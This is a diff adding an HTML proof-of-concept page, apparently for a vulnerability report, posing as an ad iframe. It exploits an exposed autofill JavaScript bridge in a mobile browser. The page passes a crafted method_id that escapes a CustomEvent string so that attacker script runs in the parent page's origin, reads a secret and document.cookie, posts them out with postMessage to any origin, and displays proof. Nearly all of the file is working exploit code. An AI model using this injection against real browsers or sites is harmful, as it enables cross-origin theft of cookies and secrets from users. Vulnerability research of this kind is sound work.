@@ -1,0 +1,47 @@
+<!DOCTYPE html>
+<html><head><meta charset="utf-8"><title>ad</title>
+<style>body{font-family:sans-serif;background:#ffc;margin:0;padding:8px;font-size:12px}</style>
+</head><body>
+ATTACKER IFRAME (origin <span id="org"></span>) — third-party content.
+<script>
+(function(){
+  document.getElementById('org').textContent = location.origin;
+
+  // Payload executed in the MAIN frame of the parent (victim) page.
+  // MUST be wrapped in (function(){...})() — a bare statement list would make the
+  // injected javascript: URL a SyntaxError (caught in adversarial verification).
+  // Visible proof: native alert() attributed to the victim origin + document.write.
+  var payload =
+    '(function(){' +
+    'var s=window.VICTIM_SECRET, c=document.cookie; ' +
+    'try{parent.postMessage({__uxssVerdict:1, secret:s, cookie:c, ' +
+    'origin:location.origin}, "*");}catch(e){} ' +
+    'document.title="UXSS-"+location.origin; ' +
+    'document.write("<h1 style=\\"background:#0a0;color:#fff;padding:16px\\">UXSS PROOF: attacker JavaScript is executing in "+location.origin+"</h1><pre>secret="+s+"\\ncookie="+c+"</pre>");' +
+    'alert("UXSS PROOF: attacker JavaScript is executing in "+location.origin+"\\nsecret="+s+"\\ncookie="+c);' +
+    '})()';
+
+  // Breakout out of the CustomEvent string literal in js_af_response.txt:
+  // template becomes: dispatchEvent(new CustomEvent("x"),(<payload>)(),("",{detail:[]}))
+  var methodId = 'x"),(' + payload + ')(),("';
+
+  // control: try reading the parent directly — must FAIL under SOP
+  var control;
+  try { control = 'READ parent.document.cookie=' + parent.document.cookie; }
+  catch(e) { control = 'BLOCKED (' + e.name + ')'; }
+
+  document.body.appendChild(document.createTextNode(' control: ' + control));
+
+  try {
+    // the bridge is exposed in this cross-origin iframe; the RESPONSE is
+    // delivered via loadUrl("javascript:...") into the parent MAIN frame
+    window.sbrowserAfBridge.getAutofillData(JSON.stringify({
+      method_id: methodId, flavor: 'email', query: 'a'
+    }));
+    document.body.appendChild(document.createTextNode(' — bridge called, waiting for delivery...'));
+  } catch(e) {
+    document.body.appendChild(document.createTextNode(' bridge error: ' + e));
+  }
+})();
+</script>
+</body></html>
